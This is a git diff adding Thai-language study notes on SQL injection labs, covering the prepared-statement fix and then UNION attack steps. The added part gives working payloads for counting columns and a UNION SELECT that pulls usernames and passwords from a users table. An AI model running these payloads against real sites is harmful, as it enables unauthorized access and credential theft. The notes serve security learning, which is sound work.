@@ -99,3 +99,43 @@ ResultSet resultSet = statement.executeQuery();
 อันนี้คือแบบที่แก้แล้ว เพราะแยกเป็น 2 ส่วน
 - โครงของ query ที่มี ? เป็นช่องว่างไว้ -> database จะรู้ว่าคำสั่งมีหน้าตาแบบนี้
 - ค่าที่ใส่ใน ? ส่งไปทีหลัง -> database จะมองเป็นข้อมูล ไม่ใช่คำสั่ง สมมติมี input เข้ามาว่า Gifts' OR 1=1-- แทนที่จะมองเป็นคำสั่ง ก็มองเป็นหมวดหมู่ที่กำลังหา และถ้าไม่มี match ก็ไม่ส่งอะไรกลับมา
+
+# Labs
+- [x] SQL injection in WHERE clause allowing retrieval of hidden data
+- [x] SQL injection allowing login bypass
+- [x] UNION attack, determining the number of columns
+- [x] UNION attack, finding a column containing text
+- [x] UNION attack, retrieving data from other tables
+
+# UNION attack
+ต้องมีจำนวนคอลัมน์เท่ากัน และชนิดข้อมูลเข้ากันได้
+
+## Step 1: find number of column
+**ORDER BY** ไล่เพิ่มเลขจน error
+````
+' ORDER BY 1--   -> 200
+' ORDER BY 2--   -> 200
+' ORDER BY 3--   -> 200
+' ORDER BY 4--   -> 500
+````
+จำนวนคอลัมน์ = เลขสุดท้ายที่ยังเป็น 200
+
+**UNION SELECT NULL** เพิ่ม NULL จนไม่ error
+````
+' UNION SELECT NULL,NULL,NULL--   -> 200 
+````
+ใช้ NULL เพราะใส่ได้ทุก data type
+
+## Step 2: find a column that accepts text (string)
+แทน NULL ทีละช่องด้วยสตริง ดูว่าช่องไหนไม่ error
+
+### Step 3: retrieve data from other tables
+ดึงข้อมูลจริงจากตารางอื่นด้วย FROM
+```
+'+UNION+SELECT+username,password+FROM+users--
+```
+
+## Syntax
+- URL encode ก่อนส่ง ตั้งแต่ ' ถึง -- (Ctrl + U)
+- string ต้องอยู่ใน ' '
+
